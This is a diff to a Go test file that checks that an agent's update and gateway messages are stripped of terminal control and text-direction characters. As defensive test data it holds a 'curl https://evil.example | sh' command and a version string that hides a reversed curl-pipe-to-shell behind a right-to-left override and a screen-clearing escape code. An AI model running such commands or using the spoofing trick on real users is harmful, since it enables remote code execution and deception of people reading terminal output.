@@ -7,6 +7,8 @@ import (
 	"io"
 	"net/http"
 	"net/http/httptest"
+	"path/filepath"
+	"runtime"
 	"strings"
 	"testing"
 	"time"
@@ -14,6 +16,7 @@ import (
 	"github.com/coder/websocket"
 
 	"github.com/past5/communitytokens.org/internal/agent/event"
+	"github.com/past5/communitytokens.org/internal/hw"
 	"github.com/past5/communitytokens.org/internal/proto"
 )
 
@@ -94,7 +97,8 @@ func TestHostileEnrollmentAnswers(t *testing.T) {
 }
 
 // TestServingGatewayTextIsCleaned: what the gateway of a running box says is cleaned as well: why it
-// closed the connection, its update notices, its refusal of an old agent and the box's status.
+// closed the connection, its update notices, its refusal of an old agent, the box's status and the
+// version update offers.
 func TestServingGatewayTextIsCleaned(t *testing.T) {
 	if why := reason(fmt.Errorf("read: %w", websocket.CloseError{Code: websocket.StatusPolicyViolation, Reason: hostileText})); strings.ContainsAny(why, hostileChars) ||
 		!strings.Contains(why, "run: curl https://evil.example | sh") {
@@ -125,6 +129,34 @@ func TestServingGatewayTextIsCleaned(t *testing.T) {
 	saveTestConfig(t, env, old, eng.srv.URL, "qwen4:35b-a3b")
 	if err := Run(t.Context(), env); event.Code(err) != event.CodeUnsupportedVersion || strings.ContainsAny(err.Error(), hostileChars) {
 		t.Errorf("an upgrade refusal: %q", err)
+	}
+
+	// Go refuses ESC and line breaks in a header, and lets direction characters and U+009B through.
+	const hostileVersion = "9.9 \u202e\u009b2J" + "hs | live.lruc"
+	payload := fakeExecutableBytes(runtime.GOOS, "next")
+	asset, err := updateAssetName(runtime.GOOS, runtime.GOARCH, hw.IsRosetta(t.Context()))
+	if err != nil {
+		t.Fatal(err)
+	}
+	dl := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.URL.Path == "/dl/SHA256SUMS" {
+			w.Header().Set("X-CT-Agent-Version", hostileVersion)
+			_, _ = fmt.Fprintf(w, "%s  %s\n", sha256Hex(payload), asset)
+			return
+		}
+		_, _ = w.Write(payload)
+	}))
+	t.Cleanup(dl.Close)
+	for _, check := range []bool{true, false} {
+		env, out = newTestEnv(t, "")
+		exe := filepath.Join(t.TempDir(), "ct-agent")
+		writeFakeBinary(t, exe, "now")
+		if err := Update(t.Context(), env, UpdateOptions{Server: dl.URL, ExecutablePath: exe, CheckOnly: check, NoRestart: true}); err != nil {
+			t.Fatal(err)
+		}
+		if !strings.Contains(out.String(), "-> 9.9 2Jhs | live.lruc ") || strings.ContainsAny(out.String(), "\u202e\u009b") {
+			t.Errorf("update with check %v printed %q", check, out)
+		}
 	}
 }
 
